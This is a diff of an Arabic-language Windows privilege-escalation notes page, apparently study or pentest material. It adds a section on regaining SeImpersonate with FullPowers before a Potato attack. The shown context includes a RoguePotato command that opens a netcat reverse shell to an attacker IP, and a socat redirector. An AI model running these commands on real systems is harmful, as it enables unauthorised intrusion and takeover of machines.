@@ -32,7 +32,7 @@
 <a class="lang" href="en/Windows-Local-PrivEsc.html" lang="en" hreflang="en">English</a>
 </header>
 <div class="layout">
-<nav id="nav" aria-label="النوتات والأقسام"><ol class="path"><li class="band b1"><span class="held">معاك يوزر عادي</span><ol><li><a class="stop" href="AD-Enumeration-Cheatsheet.html" dir="ltr">Enumeration</a></li><li class="cur"><a class="stop" href="Windows-Local-PrivEsc.html" aria-current="page" dir="ltr">Windows Local PrivEsc</a><ol class="toc"><li><a href="#Windows-Local-PrivEsc-s2">0. المنهجية (Methodology)</a><ol><li><a href="#Windows-Local-PrivEsc-s3">نظرية سريعة لازم تفهمها</a></li></ol></li><li><a href="#Windows-Local-PrivEsc-s7">1. Basic Enumeration</a><ol><li><a href="#Windows-Local-PrivEsc-s8">النظام</a></li><li><a href="#Windows-Local-PrivEsc-s9">اليوزر الحالي</a></li><li><a href="#Windows-Local-PrivEsc-s10">البيئة والملفات التنفيذية</a></li><li><a href="#Windows-Local-PrivEsc-s11">الشبكة</a></li><li><a href="#Windows-Local-PrivEsc-s12">الحماية</a></li><li><a href="#Windows-Local-PrivEsc-s13">إعدادات حماية الـ Credentials والـ Logging</a></li><li><a href="#Windows-Local-PrivEsc-s14">الـ Drives والـ Proxy</a></li></ol></li><li><a href="#Windows-Local-PrivEsc-s15">2. Users, Groups &amp; Permissions</a><ol><li><a href="#Windows-Local-PrivEsc-s16">الجروبات المميزة (Privileged Groups)</a></li><li><a href="#Windows-Local-PrivEsc-s17">صلاحيات الملفات (icacls)</a></li><li><a href="#Windows-Local-PrivEsc-s18">accesschk (Sysinternals)</a></li></ol></li><li><a href="#Windows-Local-PrivEsc-s19">3. Hunting for Credentials (الباسوردات المتخزنة)</a><ol><li><a href="#Windows-Local-PrivEsc-s20">البحث في الملفات</a></li><li><a href="#Windows-Local-PrivEsc-s21">PowerShell History و Transcripts</a></li><li><a href="#Windows-Local-PrivEsc-s22">ملفات التسطيب (Unattend / Sysprep)</a></li><li><a href="#Windows-Local-PrivEsc-s23">Registry</a></li><li><a href="#Windows-Local-PrivEsc-s24">Wi-Fi</a></li><li><a href="#Windows-Local-PrivEsc-s25">IIS / Web Configs</a></li><li><a href="#Windows-Local-PrivEsc-s26">Saved PowerShell Credentials (Export-Clixml)</a></li><li><a href="#Windows-Local-PrivEsc-s27">RDP</a></li><li><a href="#Windows-Local-PrivEsc-s28">الأوامر اللي اتشغلت مؤخرًا (RunMRU)</a></li><li><a href="#Windows-Local-PrivEsc-s29">Sticky Notes</a></li><li><a href="#Windows-Local-PrivEsc-s30">SAM &amp; SYSTEM Backups</a></li><li><a href="#Windows-Local-PrivEsc-s31">GPP Passwords (Group Policy Preferences)</a></li><li><a href="#Windows-Local-PrivEsc-s32">Cloud Credentials</a></li><li><a href="#Windows-Local-PrivEsc-s33">SSH Keys</a></li><li><a href="#Windows-Local-PrivEsc-s34">OpenVPN / Wi-Fi / Browsers</a></li><li><a href="#Windows-Local-PrivEsc-s35">Recycle Bin</a></li><li><a href="#Windows-Local-PrivEsc-s36">Alternate Data Streams (ADS)</a></li><li><a href="#Windows-Local-PrivEsc-s37">Leaked Credentials في Git Repos</a></li><li><a href="#Windows-Local-PrivEsc-s38">Hardcoded Credentials (Decompiling)</a></li><li><a href="#Windows-Local-PrivEsc-s39">Credentials في ذاكرة الـ Processes</a></li><li><a href="#Windows-Local-PrivEsc-s40">مراقبة الـ Command Lines</a></li><li><a href="#Windows-Local-PrivEsc-s41">SCCM Network Access Account</a></li><li><a href="#Windows-Local-PrivEsc-s42">أدوات بتدوّر على الباسوردات أوتوماتيك</a></li></ol></li><li><a href="#Windows-Local-PrivEsc-s43">4. Credential Manager &amp; Windows Vault</a></li><li><a href="#Windows-Local-PrivEsc-s44">5. DPAPI (Data Protection API)</a><ol><li><a href="#Windows-Local-PrivEsc-s45">الفكرة</a></li><li><a href="#Windows-Local-PrivEsc-s46">أماكن الملفات</a></li><li><a href="#Windows-Local-PrivEsc-s47">طرق استخراج الـ Master Keys</a></li><li><a href="#Windows-Local-PrivEsc-s48">البحث عن DPAPI Blobs في أي مكان</a></li><li><a href="#Windows-Local-PrivEsc-s49">SharpDPAPI – من context اليوزر vs من context تاني</a></li></ol></li><li><a href="#Windows-Local-PrivEsc-s50">Browser Credentials Extraction</a><ol><li><a href="#Windows-Local-PrivEsc-s51">أماكن الملفات</a></li><li><a href="#Windows-Local-PrivEsc-s52">إزاي Chrome بيشفّر (Chromium)</a></li><li><a href="#Windows-Local-PrivEsc-s53">SharpChrome (جزء من SharpDPAPI)</a></li><li><a href="#Windows-Local-PrivEsc-s54">HackBrowserData</a></li><li><a href="#Windows-Local-PrivEsc-s55">LaZagne</a></li><li><a href="#Windows-Local-PrivEsc-s56">App-Bound Encryption (v20)</a></li><li><a href="#Windows-Local-PrivEsc-s58">Firefox</a></li><li><a href="#Windows-Local-PrivEsc-s59">يدوي: قراءة الـ SQLite</a></li></ol></li><li><a href="#Windows-Local-PrivEsc-s60">6. Token Privileges Abuse</a><ol><li><a href="#Windows-Local-PrivEsc-s61">الفكرة</a></li><li><a href="#Windows-Local-PrivEsc-s62">SeImpersonatePrivilege – Potatoes</a></li><li><a href="#Windows-Local-PrivEsc-s69">SeBackupPrivilege</a></li><li><a href="#Windows-Local-PrivEsc-s71">SeRestorePrivilege / SeTakeOwnershipPrivilege</a></li><li><a href="#Windows-Local-PrivEsc-s72">SeDebugPrivilege</a></li><li><a href="#Windows-Local-PrivEsc-s73">SeManageVolumePrivilege</a></li></ol></li><li><a href="#Windows-Local-PrivEsc-s74">7. Services Exploitation</a><ol><li><a href="#Windows-Local-PrivEsc-s75">Enumeration</a></li><li><a href="#Windows-Local-PrivEsc-s76">فهم الـ SDDL بتاع الـ Services</a></li><li><a href="#Windows-Local-PrivEsc-s77">7.1 Weak Service Permissions (تعديل الـ binPath)</a></li><li><a href="#Windows-Local-PrivEsc-s78">7.2 Weak Service Binary Permissions</a></li><li><a href="#Windows-Local-PrivEsc-s79">7.3 Unquoted Service Path</a></li><li><a href="#Windows-Local-PrivEsc-s80">7.4 Weak Service Registry Permissions</a></li><li><a href="#Windows-Local-PrivEsc-s81">7.5 Registry AppendData / CreateSubKey (Perfusion)</a></li><li><a href="#Windows-Local-PrivEsc-s82">7.6 Recovery Actions</a></li><li><a href="#Windows-Local-PrivEsc-s83">7.7 Service مقفولة (Disabled)</a></li><li><a href="#Windows-Local-PrivEsc-s84">إدارة الـ Services</a></li><li><a href="#Windows-Local-PrivEsc-s85">الـ DLLs اللي بتحمّلها service</a></li></ol></li><li><a href="#Windows-Local-PrivEsc-s86">8. Programs &amp; Processes</a><ol><li><a href="#Windows-Local-PrivEsc-s87">فولدرات البرامج القابلة للكتابة</a></li><li><a href="#Windows-Local-PrivEsc-s88">برامج GUI شغالة كـ SYSTEM (Insecure GUI Apps)</a></li><li><a href="#Windows-Local-PrivEsc-s89">Drivers</a></li><li><a href="#Windows-Local-PrivEsc-s90">Windows Subsystem for Linux (WSL)</a></li></ol></li><li><a href="#Windows-Local-PrivEsc-s91">9. DLL Hijacking</a><ol><li><a href="#Windows-Local-PrivEsc-s92">الفكرة</a></li><li><a href="#Windows-Local-PrivEsc-s93">ترتيب البحث (SafeDllSearchMode مفعّل – الافتراضي)</a></li><li><a href="#Windows-Local-PrivEsc-s94">إزاي تلاقي DLL ناقصة؟ (Process Monitor)</a></li><li><a href="#Windows-Local-PrivEsc-s95">كتابة الـ DLL</a></li></ol></li><li><a href="#Windows-Local-PrivEsc-s96">10. Registry Abuse</a><ol><li><a href="#Windows-Local-PrivEsc-s97">10.1 AlwaysInstallElevated</a></li><li><a href="#Windows-Local-PrivEsc-s98">10.2 Service ImagePath</a></li><li><a href="#Windows-Local-PrivEsc-s99">10.3 AppInit_DLLs</a></li><li><a href="#Windows-Local-PrivEsc-s100">10.4 Run / RunOnce</a></li><li><a href="#Windows-Local-PrivEsc-s101">10.4.1 Startup Folder</a></li><li><a href="#Windows-Local-PrivEsc-s102">10.4.2 Autoruns (كل أماكن التشغيل التلقائي)</a></li><li><a href="#Windows-Local-PrivEsc-s103">10.4.3 COM Hijacking / COM DLL Overwriting</a></li><li><a href="#Windows-Local-PrivEsc-s104">10.5 Winlogon (Shell / Userinit)</a></li><li><a href="#Windows-Local-PrivEsc-s105">10.6 Registry Hives (للمعرفة)</a></li></ol></li><li><a href="#Windows-Local-PrivEsc-s106">11. Scheduled Tasks</a></li><li><a href="#Windows-Local-PrivEsc-s107">12. UAC Bypass</a><ol><li><a href="#Windows-Local-PrivEsc-s108">الفكرة</a></li><li><a href="#Windows-Local-PrivEsc-s109">مستوى 0 – مفيش prompt</a></li><li><a href="#Windows-Local-PrivEsc-s110">مستوى 5 (الافتراضي) – fodhelper</a></li><li><a href="#Windows-Local-PrivEsc-s111">مستويات 1-4</a></li></ol></li><li><a href="#Windows-Local-PrivEsc-s112">13. Windows Hashes</a><ol><li><a href="#Windows-Local-PrivEsc-s113">أنواع الـ Hashes</a></li><li><a href="#Windows-Local-PrivEsc-s114">إزاي بتتحسب</a></li><li><a href="#Windows-Local-PrivEsc-s115">Dump الـ Hashes</a></li><li><a href="#Windows-Local-PrivEsc-s116">سرقة Net-NTLM بـ Responder</a></li><li><a href="#Windows-Local-PrivEsc-s117">الكسر</a></li></ol></li><li><a href="#Windows-Local-PrivEsc-s118">14. Leaked Handles</a><ol><li><a href="#Windows-Local-PrivEsc-s119">الفكرة</a></li></ol></li><li><a href="#Windows-Local-PrivEsc-s120">15. Missing Patches &amp; Kernel Exploits</a><ol><li><a href="#Windows-Local-PrivEsc-s121">WES-NG</a></li><li><a href="#Windows-Local-PrivEsc-s122">HiveNightmare / SeriousSAM (CVE-2021-36934)</a></li></ol></li><li><a href="#Windows-Local-PrivEsc-s123">16. GPO Abuse (Local Admin عن طريق GPO)</a></li><li><a href="#Windows-Local-PrivEsc-s124">Feature Abuse – Jenkins (Enterprise Applications)</a></li><li><a href="#Windows-Local-PrivEsc-s125">WSUS over HTTP</a></li><li><a href="#Windows-Local-PrivEsc-s126">KrbRelayUp (Domain-joined)</a></li><li><a href="#Windows-Local-PrivEsc-s127">Named Pipe Client Impersonation</a></li><li><a href="#Windows-Local-PrivEsc-s128">CVE-2019-1388 (Certificate Dialog)</a></li><li><a href="#Windows-Local-PrivEsc-s129">Arbitrary File Delete / Move → SYSTEM</a></li><li><a href="#Windows-Local-PrivEsc-s130">ShieldBreak – استغلال Microsoft Defender نفسه (2026)</a><ol><li><a href="#Windows-Local-PrivEsc-s131">الفكرة الأساسية</a></li><li><a href="#Windows-Local-PrivEsc-s132">سلسلة الاستغلال</a></li><li><a href="#Windows-Local-PrivEsc-s133">التقنيات اللي بيجمعها (كل واحدة لوحدها مفيدة تفهمها)</a></li><li><a href="#Windows-Local-PrivEsc-s139">العيلة: ثغرات Defender و Windows التانية من نفس الباحث (2026)</a></li><li><a href="#Windows-Local-PrivEsc-s140">Enumeration والكشف (من ناحية الدفاع والـ lab)</a></li><li><a href="#Windows-Local-PrivEsc-s141">الحماية (لحد ما الـ patch يتطبق)</a></li></ol></li><li><a href="#Windows-Local-PrivEsc-s142">From Admin / High to SYSTEM</a><ol><li><a href="#Windows-Local-PrivEsc-s143">From LOCAL SERVICE / NETWORK SERVICE to Full Privileges</a></li></ol></li><li><a href="#Windows-Local-PrivEsc-s144">17. File Transfer</a></li><li><a href="#Windows-Local-PrivEsc-s145">18. Reverse Shells</a><ol><li><a href="#Windows-Local-PrivEsc-s146">Netcat</a></li><li><a href="#Windows-Local-PrivEsc-s147">Invoke-PowerShellTcp (Nishang)</a></li><li><a href="#Windows-Local-PrivEsc-s148">msfvenom</a></li><li><a href="#Windows-Local-PrivEsc-s149">PowerShell Base64 One-liner (Python generator)</a></li></ol></li><li><a href="#Windows-Local-PrivEsc-s150">19. Cross Compilation</a></li><li><a href="#Windows-Local-PrivEsc-s151">20. Enumeration Scripts</a><ol><li><a href="#Windows-Local-PrivEsc-s152">winPEAS</a></li><li><a href="#Windows-Local-PrivEsc-s153">PrivescCheck</a></li><li><a href="#Windows-Local-PrivEsc-s154">PowerUp</a></li><li><a href="#Windows-Local-PrivEsc-s155">SharpUp / Seatbelt</a></li><li><a href="#Windows-Local-PrivEsc-s156">BeRoot</a></li><li><a href="#Windows-Local-PrivEsc-s157">Privesc (enjoiz)</a></li><li><a href="#Windows-Local-PrivEsc-s158">PrivKit (Cobalt Strike BOF)</a></li></ol></li><li><a href="#Windows-Local-PrivEsc-s159">Mitigation (الحماية من كل تكنيك)</a></li><li><a href="#Windows-Local-PrivEsc-s160">21. AMSI (للمعرفة)</a></li><li><a href="#Windows-Local-PrivEsc-s161">المراجع</a></li></ol></li><li><a class="stop" href="AD-Privilege-Escalation.html" dir="ltr">AD Privilege Escalation</a></li></ol></li><li class="band b2"><span class="held">إنت أدمن على جهاز</span><ol><li><a class="stop" href="AD-Lateral-Movement.html" dir="ltr">Lateral Movement</a></li><li><a class="stop" href="AD-Credential-Dumping.html" dir="ltr">Credential Dumping</a></li><li><a class="stop" href="AD-Kerberos-Delegation.html" dir="ltr">Kerberos Delegation</a></li></ol></li><li class="band b3"><span class="held">إنت Domain Admin</span><ol><li><a class="stop" href="AD-Domain-Persistence.html" dir="ltr">Domain Persistence</a></li><li><a class="stop" href="AD-Trusts-Cross-Forest.html" dir="ltr">Trusts and Cross-Forest</a></li></ol></li><li class="band b0"><span class="held">في أي مرحلة</span><ol><li><a class="stop" href="AD-Operational-Tips.html" dir="ltr">Operational Tips</a></li></ol></li></ol></nav>
+<nav id="nav" aria-label="النوتات والأقسام"><ol class="path"><li class="band b1"><span class="held">معاك يوزر عادي</span><ol><li><a class="stop" href="AD-Enumeration-Cheatsheet.html" dir="ltr">Enumeration</a></li><li class="cur"><a class="stop" href="Windows-Local-PrivEsc.html" aria-current="page" dir="ltr">Windows Local PrivEsc</a><ol class="toc"><li><a href="#Windows-Local-PrivEsc-s2">0. المنهجية (Methodology)</a><ol><li><a href="#Windows-Local-PrivEsc-s3">نظرية سريعة لازم تفهمها</a></li></ol></li><li><a href="#Windows-Local-PrivEsc-s7">1. Basic Enumeration</a><ol><li><a href="#Windows-Local-PrivEsc-s8">النظام</a></li><li><a href="#Windows-Local-PrivEsc-s9">اليوزر الحالي</a></li><li><a href="#Windows-Local-PrivEsc-s10">البيئة والملفات التنفيذية</a></li><li><a href="#Windows-Local-PrivEsc-s11">الشبكة</a></li><li><a href="#Windows-Local-PrivEsc-s12">الحماية</a></li><li><a href="#Windows-Local-PrivEsc-s13">إعدادات حماية الـ Credentials والـ Logging</a></li><li><a href="#Windows-Local-PrivEsc-s14">الـ Drives والـ Proxy</a></li></ol></li><li><a href="#Windows-Local-PrivEsc-s15">2. Users, Groups &amp; Permissions</a><ol><li><a href="#Windows-Local-PrivEsc-s16">الجروبات المميزة (Privileged Groups)</a></li><li><a href="#Windows-Local-PrivEsc-s17">صلاحيات الملفات (icacls)</a></li><li><a href="#Windows-Local-PrivEsc-s18">accesschk (Sysinternals)</a></li></ol></li><li><a href="#Windows-Local-PrivEsc-s19">3. Hunting for Credentials (الباسوردات المتخزنة)</a><ol><li><a href="#Windows-Local-PrivEsc-s20">البحث في الملفات</a></li><li><a href="#Windows-Local-PrivEsc-s21">PowerShell History و Transcripts</a></li><li><a href="#Windows-Local-PrivEsc-s22">ملفات التسطيب (Unattend / Sysprep)</a></li><li><a href="#Windows-Local-PrivEsc-s23">Registry</a></li><li><a href="#Windows-Local-PrivEsc-s24">Wi-Fi</a></li><li><a href="#Windows-Local-PrivEsc-s25">IIS / Web Configs</a></li><li><a href="#Windows-Local-PrivEsc-s26">Saved PowerShell Credentials (Export-Clixml)</a></li><li><a href="#Windows-Local-PrivEsc-s27">RDP</a></li><li><a href="#Windows-Local-PrivEsc-s28">الأوامر اللي اتشغلت مؤخرًا (RunMRU)</a></li><li><a href="#Windows-Local-PrivEsc-s29">Sticky Notes</a></li><li><a href="#Windows-Local-PrivEsc-s30">SAM &amp; SYSTEM Backups</a></li><li><a href="#Windows-Local-PrivEsc-s31">GPP Passwords (Group Policy Preferences)</a></li><li><a href="#Windows-Local-PrivEsc-s32">Cloud Credentials</a></li><li><a href="#Windows-Local-PrivEsc-s33">SSH Keys</a></li><li><a href="#Windows-Local-PrivEsc-s34">OpenVPN / Wi-Fi / Browsers</a></li><li><a href="#Windows-Local-PrivEsc-s35">Recycle Bin</a></li><li><a href="#Windows-Local-PrivEsc-s36">Alternate Data Streams (ADS)</a></li><li><a href="#Windows-Local-PrivEsc-s37">Leaked Credentials في Git Repos</a></li><li><a href="#Windows-Local-PrivEsc-s38">Hardcoded Credentials (Decompiling)</a></li><li><a href="#Windows-Local-PrivEsc-s39">Credentials في ذاكرة الـ Processes</a></li><li><a href="#Windows-Local-PrivEsc-s40">مراقبة الـ Command Lines</a></li><li><a href="#Windows-Local-PrivEsc-s41">SCCM Network Access Account</a></li><li><a href="#Windows-Local-PrivEsc-s42">أدوات بتدوّر على الباسوردات أوتوماتيك</a></li></ol></li><li><a href="#Windows-Local-PrivEsc-s43">4. Credential Manager &amp; Windows Vault</a></li><li><a href="#Windows-Local-PrivEsc-s44">5. DPAPI (Data Protection API)</a><ol><li><a href="#Windows-Local-PrivEsc-s45">الفكرة</a></li><li><a href="#Windows-Local-PrivEsc-s46">أماكن الملفات</a></li><li><a href="#Windows-Local-PrivEsc-s47">طرق استخراج الـ Master Keys</a></li><li><a href="#Windows-Local-PrivEsc-s48">البحث عن DPAPI Blobs في أي مكان</a></li><li><a href="#Windows-Local-PrivEsc-s49">SharpDPAPI – من context اليوزر vs من context تاني</a></li></ol></li><li><a href="#Windows-Local-PrivEsc-s50">Browser Credentials Extraction</a><ol><li><a href="#Windows-Local-PrivEsc-s51">أماكن الملفات</a></li><li><a href="#Windows-Local-PrivEsc-s52">إزاي Chrome بيشفّر (Chromium)</a></li><li><a href="#Windows-Local-PrivEsc-s53">SharpChrome (جزء من SharpDPAPI)</a></li><li><a href="#Windows-Local-PrivEsc-s54">HackBrowserData</a></li><li><a href="#Windows-Local-PrivEsc-s55">LaZagne</a></li><li><a href="#Windows-Local-PrivEsc-s56">App-Bound Encryption (v20)</a></li><li><a href="#Windows-Local-PrivEsc-s58">Firefox</a></li><li><a href="#Windows-Local-PrivEsc-s59">يدوي: قراءة الـ SQLite</a></li></ol></li><li><a href="#Windows-Local-PrivEsc-s60">6. Token Privileges Abuse</a><ol><li><a href="#Windows-Local-PrivEsc-s61">الفكرة</a></li><li><a href="#Windows-Local-PrivEsc-s62">SeImpersonatePrivilege – Potatoes</a></li><li><a href="#Windows-Local-PrivEsc-s69">سيناريو: الـ SeImpersonate مش موجود (Restricted Token) ← FullPowers ← Potato</a></li><li><a href="#Windows-Local-PrivEsc-s70">SeBackupPrivilege</a></li><li><a href="#Windows-Local-PrivEsc-s72">SeRestorePrivilege / SeTakeOwnershipPrivilege</a></li><li><a href="#Windows-Local-PrivEsc-s73">SeDebugPrivilege</a></li><li><a href="#Windows-Local-PrivEsc-s74">SeManageVolumePrivilege</a></li></ol></li><li><a href="#Windows-Local-PrivEsc-s75">7. Services Exploitation</a><ol><li><a href="#Windows-Local-PrivEsc-s76">Enumeration</a></li><li><a href="#Windows-Local-PrivEsc-s77">فهم الـ SDDL بتاع الـ Services</a></li><li><a href="#Windows-Local-PrivEsc-s78">7.1 Weak Service Permissions (تعديل الـ binPath)</a></li><li><a href="#Windows-Local-PrivEsc-s79">7.2 Weak Service Binary Permissions</a></li><li><a href="#Windows-Local-PrivEsc-s80">7.3 Unquoted Service Path</a></li><li><a href="#Windows-Local-PrivEsc-s81">7.4 Weak Service Registry Permissions</a></li><li><a href="#Windows-Local-PrivEsc-s82">7.5 Registry AppendData / CreateSubKey (Perfusion)</a></li><li><a href="#Windows-Local-PrivEsc-s83">7.6 Recovery Actions</a></li><li><a href="#Windows-Local-PrivEsc-s84">7.7 Service مقفولة (Disabled)</a></li><li><a href="#Windows-Local-PrivEsc-s85">إدارة الـ Services</a></li><li><a href="#Windows-Local-PrivEsc-s86">الـ DLLs اللي بتحمّلها service</a></li></ol></li><li><a href="#Windows-Local-PrivEsc-s87">8. Programs &amp; Processes</a><ol><li><a href="#Windows-Local-PrivEsc-s88">فولدرات البرامج القابلة للكتابة</a></li><li><a href="#Windows-Local-PrivEsc-s89">برامج GUI شغالة كـ SYSTEM (Insecure GUI Apps)</a></li><li><a href="#Windows-Local-PrivEsc-s90">Drivers</a></li><li><a href="#Windows-Local-PrivEsc-s91">Windows Subsystem for Linux (WSL)</a></li></ol></li><li><a href="#Windows-Local-PrivEsc-s92">9. DLL Hijacking</a><ol><li><a href="#Windows-Local-PrivEsc-s93">الفكرة</a></li><li><a href="#Windows-Local-PrivEsc-s94">ترتيب البحث (SafeDllSearchMode مفعّل – الافتراضي)</a></li><li><a href="#Windows-Local-PrivEsc-s95">إزاي تلاقي DLL ناقصة؟ (Process Monitor)</a></li><li><a href="#Windows-Local-PrivEsc-s96">كتابة الـ DLL</a></li></ol></li><li><a href="#Windows-Local-PrivEsc-s97">10. Registry Abuse</a><ol><li><a href="#Windows-Local-PrivEsc-s98">10.1 AlwaysInstallElevated</a></li><li><a href="#Windows-Local-PrivEsc-s99">10.2 Service ImagePath</a></li><li><a href="#Windows-Local-PrivEsc-s100">10.3 AppInit_DLLs</a></li><li><a href="#Windows-Local-PrivEsc-s101">10.4 Run / RunOnce</a></li><li><a href="#Windows-Local-PrivEsc-s102">10.4.1 Startup Folder</a></li><li><a href="#Windows-Local-PrivEsc-s103">10.4.2 Autoruns (كل أماكن التشغيل التلقائي)</a></li><li><a href="#Windows-Local-PrivEsc-s104">10.4.3 COM Hijacking / COM DLL Overwriting</a></li><li><a href="#Windows-Local-PrivEsc-s105">10.5 Winlogon (Shell / Userinit)</a></li><li><a href="#Windows-Local-PrivEsc-s106">10.6 Registry Hives (للمعرفة)</a></li></ol></li><li><a href="#Windows-Local-PrivEsc-s107">11. Scheduled Tasks</a></li><li><a href="#Windows-Local-PrivEsc-s108">12. UAC Bypass</a><ol><li><a href="#Windows-Local-PrivEsc-s109">الفكرة</a></li><li><a href="#Windows-Local-PrivEsc-s110">مستوى 0 – مفيش prompt</a></li><li><a href="#Windows-Local-PrivEsc-s111">مستوى 5 (الافتراضي) – fodhelper</a></li><li><a href="#Windows-Local-PrivEsc-s112">مستويات 1-4</a></li></ol></li><li><a href="#Windows-Local-PrivEsc-s113">13. Windows Hashes</a><ol><li><a href="#Windows-Local-PrivEsc-s114">أنواع الـ Hashes</a></li><li><a href="#Windows-Local-PrivEsc-s115">إزاي بتتحسب</a></li><li><a href="#Windows-Local-PrivEsc-s116">Dump الـ Hashes</a></li><li><a href="#Windows-Local-PrivEsc-s117">سرقة Net-NTLM بـ Responder</a></li><li><a href="#Windows-Local-PrivEsc-s118">الكسر</a></li></ol></li><li><a href="#Windows-Local-PrivEsc-s119">14. Leaked Handles</a><ol><li><a href="#Windows-Local-PrivEsc-s120">الفكرة</a></li></ol></li><li><a href="#Windows-Local-PrivEsc-s121">15. Missing Patches &amp; Kernel Exploits</a><ol><li><a href="#Windows-Local-PrivEsc-s122">WES-NG</a></li><li><a href="#Windows-Local-PrivEsc-s123">HiveNightmare / SeriousSAM (CVE-2021-36934)</a></li></ol></li><li><a href="#Windows-Local-PrivEsc-s124">16. GPO Abuse (Local Admin عن طريق GPO)</a></li><li><a href="#Windows-Local-PrivEsc-s125">Feature Abuse – Jenkins (Enterprise Applications)</a></li><li><a href="#Windows-Local-PrivEsc-s126">WSUS over HTTP</a></li><li><a href="#Windows-Local-PrivEsc-s127">KrbRelayUp (Domain-joined)</a></li><li><a href="#Windows-Local-PrivEsc-s128">Named Pipe Client Impersonation</a></li><li><a href="#Windows-Local-PrivEsc-s129">CVE-2019-1388 (Certificate Dialog)</a></li><li><a href="#Windows-Local-PrivEsc-s130">Arbitrary File Delete / Move → SYSTEM</a></li><li><a href="#Windows-Local-PrivEsc-s131">ShieldBreak – استغلال Microsoft Defender نفسه (2026)</a><ol><li><a href="#Windows-Local-PrivEsc-s132">الفكرة الأساسية</a></li><li><a href="#Windows-Local-PrivEsc-s133">سلسلة الاستغلال</a></li><li><a href="#Windows-Local-PrivEsc-s134">التقنيات اللي بيجمعها (كل واحدة لوحدها مفيدة تفهمها)</a></li><li><a href="#Windows-Local-PrivEsc-s140">العيلة: ثغرات Defender و Windows التانية من نفس الباحث (2026)</a></li><li><a href="#Windows-Local-PrivEsc-s141">Enumeration والكشف (من ناحية الدفاع والـ lab)</a></li><li><a href="#Windows-Local-PrivEsc-s142">الحماية (لحد ما الـ patch يتطبق)</a></li></ol></li><li><a href="#Windows-Local-PrivEsc-s143">From Admin / High to SYSTEM</a><ol><li><a href="#Windows-Local-PrivEsc-s144">From LOCAL SERVICE / NETWORK SERVICE to Full Privileges</a></li></ol></li><li><a href="#Windows-Local-PrivEsc-s145">17. File Transfer</a></li><li><a href="#Windows-Local-PrivEsc-s146">18. Reverse Shells</a><ol><li><a href="#Windows-Local-PrivEsc-s147">Netcat</a></li><li><a href="#Windows-Local-PrivEsc-s148">Invoke-PowerShellTcp (Nishang)</a></li><li><a href="#Windows-Local-PrivEsc-s149">msfvenom</a></li><li><a href="#Windows-Local-PrivEsc-s150">PowerShell Base64 One-liner (Python generator)</a></li></ol></li><li><a href="#Windows-Local-PrivEsc-s151">19. Cross Compilation</a></li><li><a href="#Windows-Local-PrivEsc-s152">20. Enumeration Scripts</a><ol><li><a href="#Windows-Local-PrivEsc-s153">winPEAS</a></li><li><a href="#Windows-Local-PrivEsc-s154">PrivescCheck</a></li><li><a href="#Windows-Local-PrivEsc-s155">PowerUp</a></li><li><a href="#Windows-Local-PrivEsc-s156">SharpUp / Seatbelt</a></li><li><a href="#Windows-Local-PrivEsc-s157">BeRoot</a></li><li><a href="#Windows-Local-PrivEsc-s158">Privesc (enjoiz)</a></li><li><a href="#Windows-Local-PrivEsc-s159">PrivKit (Cobalt Strike BOF)</a></li></ol></li><li><a href="#Windows-Local-PrivEsc-s160">Mitigation (الحماية من كل تكنيك)</a></li><li><a href="#Windows-Local-PrivEsc-s161">21. AMSI (للمعرفة)</a></li><li><a href="#Windows-Local-PrivEsc-s162">المراجع</a></li></ol></li><li><a class="stop" href="AD-Privilege-Escalation.html" dir="ltr">AD Privilege Escalation</a></li></ol></li><li class="band b2"><span class="held">إنت أدمن على جهاز</span><ol><li><a class="stop" href="AD-Lateral-Movement.html" dir="ltr">Lateral Movement</a></li><li><a class="stop" href="AD-Credential-Dumping.html" dir="ltr">Credential Dumping</a></li><li><a class="stop" href="AD-Kerberos-Delegation.html" dir="ltr">Kerberos Delegation</a></li></ol></li><li class="band b3"><span class="held">إنت Domain Admin</span><ol><li><a class="stop" href="AD-Domain-Persistence.html" dir="ltr">Domain Persistence</a></li><li><a class="stop" href="AD-Trusts-Cross-Forest.html" dir="ltr">Trusts and Cross-Forest</a></li></ol></li><li class="band b0"><span class="held">في أي مرحلة</span><ol><li><a class="stop" href="AD-Operational-Tips.html" dir="ltr">Operational Tips</a></li></ol></li></ol></nav>
 <main id="main" tabindex="-1"><article class="prose">
 <h1 id="Windows-Local-PrivEsc-s1">Windows Local Privilege Escalation – Notes</h1>
 <p class="need b1"><span>محتاج تبدأ وإنت:</span> معاك يوزر عادي</p>
@@ -777,7 +777,62 @@ sudo socat tcp-listen:135,reuseaddr,fork tcp:&lt;VICTIM_IP&gt;:9999</code></pre>
 <div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="rtl">على الضحية</bdi></span>
 .\RoguePotato.exe -r &lt;ATTACKER_IP&gt; -e &quot;C:\Users\Public\nc64.exe &lt;ATTACKER_IP&gt; &lt;PORT&gt; -e cmd&quot; -l 9999</code></pre></div>
 <p class="k k-note"><strong>الشرح‏:‏</strong> ويندوز الحديث مبيسمحش يتعمل OXID resolve على بورت غير 135‏،‏ فبتشغّل redirector على جهازك (بورت 135) يرجّع الطلب للضحية على بورت إنت مختاره‏.‏</p>
-<h3 id="Windows-Local-PrivEsc-s69">SeBackupPrivilege <a class="anchor" href="#Windows-Local-PrivEsc-s69" aria-label="لينك القسم ده">#</a></h3>
+<h3 id="Windows-Local-PrivEsc-s69">سيناريو‏:‏ الـ SeImpersonate مش موجود (Restricted Token) ‏←‏ FullPowers ‏←‏ Potato <a class="anchor" href="#Windows-Local-PrivEsc-s69" aria-label="لينك القسم ده">#</a></h3>
+<p class="tools"><a class="tool" dir="ltr" href="https://github.com/itm4n/FullPowers"><svg aria-hidden="true"><use href="#i-git"/></svg>itm4n/FullPowers</a></p>
+<p class="k k-note"><strong>الموقف‏:‏</strong> وصلت لـ shell بحساب <code>LOCAL SERVICE</code> أو <code>NETWORK SERVICE</code>‏،‏ ومستني تلاقي SeImpersonatePrivilege عشان تشغّل Potato‏،‏ بس <code>whoami /priv</code> بيطلع privilege أو اتنين بس‏.‏ الحساب نفسه من حقه الـ privilege‏،‏ لكن الـ service متظبطة تشتغل بـ <strong>token متفلتر</strong> (privileges أقل من الافتراضي)‏،‏ والـ shell بتاعك ورث الـ token ده‏.‏</p>
+<figure class="diagram" dir="ltr"><pre class="mermaid" dir="ltr">flowchart TD
+    A[Shell بحساب LOCAL SERVICE&lt;br/&gt;أو NETWORK SERVICE] --&gt; B{SeImpersonate موجود&lt;br/&gt;في whoami /priv ؟}
+    B -- أيوه --&gt; P[Potato&lt;br/&gt;GodPotato / PrintSpoofer]
+    B -- لأ: token متفلتر --&gt; F[FullPowers أو scheduled task&lt;br/&gt;بنفس الحساب]
